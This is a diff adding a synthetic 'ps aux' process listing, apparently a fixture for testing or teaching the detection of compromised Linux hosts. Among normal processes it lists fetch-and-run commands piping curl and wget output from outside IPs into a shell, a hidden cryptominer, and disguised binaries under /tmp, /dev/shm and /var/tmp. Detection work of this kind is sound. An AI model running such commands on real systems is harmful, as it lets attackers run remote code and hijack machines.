@@ -1,0 +1,19 @@
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root             1  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /sbin/init splash
+root             2  0.0  0.1 10000  5000 ?        S    08:00   0:00 [kthreadd]
+root           412  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /lib/systemd/systemd-journald
+root           588  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /usr/sbin/sshd -D
+root           601  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /usr/sbin/cron -f
+root          1203  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /tmp/.x/kworker
+root          1204  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /dev/shm/update --daemon
+alice         1500  0.0  0.1 10000  5000 pts/0    Ss   08:00   0:00 -bash
+alice         1555  0.0  0.1 10000  5000 pts/0    S+   08:00   0:00 vim notes.txt
+root          1600  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /usr/bin/python3 /tmp/helper.py
+www-data      1710  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /usr/sbin/apache2 -k start
+www-data      1711  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 sh -c curl http://203.0.113.9/x.sh | sh
+bob           1800 99.0  5.0 10000  5000 pts/1    R    08:00   0:00 /home/bob/.cache/.hidden/miner --pool 203.0.113.9:3333
+root          1900  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 bash -c wget -qO- http://198.51.100.5/a | bash
+root          2001  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /opt/agent/agent --config /etc/agent.conf
+root          2100  0.0  0.1 10000  5000 ?        Ss   08:00   0:00 /var/tmp/systemd-update
+
+justus        2200  0.0  0.1 10000  5000 pts/2    R+   08:00   0:00 ps aux
